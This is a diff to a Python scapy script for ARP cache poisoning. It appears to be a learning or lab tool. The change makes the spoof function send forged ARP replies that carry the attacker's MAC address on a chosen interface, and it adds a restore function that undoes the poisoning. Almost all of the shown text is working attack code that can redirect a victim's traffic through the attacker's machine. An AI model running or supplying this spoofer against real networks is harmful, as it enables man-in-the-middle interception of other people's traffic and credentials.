@@ -1,5 +1,6 @@
 from scapy.all import *
 from scapy.layers.l2 import ARP, Ether
+import time
 
 def listen_arp_request() -> PacketList:
     pkt = sniff(filter="arp", count = 1)
@@ -30,7 +31,7 @@ def get_mac(target_ip: str):
     else:
         return None
 
-def spoof(target_ip: str, spoofed_ip: str):
+def spoof(target_ip: str, spoofed_ip: str, attacker_mac: str, iface: str):
 
     target_mac = get_mac(target_ip)
 
@@ -39,10 +40,20 @@ def spoof(target_ip: str, spoofed_ip: str):
         return
 
     # Creates a spoofed ARP reply 
-    arp_reply = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoofed_ip)
+    arp_reply = ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoofed_ip, hwsrc=attacker_mac)
 
     # combines the ARP reply with an Ethernet frame and transmits it
-    sendp(Ether(dst=target_mac) / arp_reply, verbose=False)
+    sendp(Ether(dst=target_mac) / arp_reply, iface=iface, verbose=False)
+
+def restore(victim_ip: str, victim_mac: str, gateway_ip: str, gateway_mac: str, iface: str):
+    """
+    Restore ARP tables by undoing the ARP poisoning.
+    """
+    sendp(Ether(dst=victim_mac) / ARP(op=2, psrc=gateway_ip, hwsrc=gateway_mac, pdst=victim_ip, hwdst=victim_mac), iface=iface, verbose=False)
+    sendp(Ether(dst=gateway_mac) / ARP(op=2, psrc=victim_ip, hwsrc=victim_mac, pdst=gateway_ip, hwdst=gateway_mac), iface=iface, verbose=False)
+
+    time.sleep(3)
+
 
 def main():
     
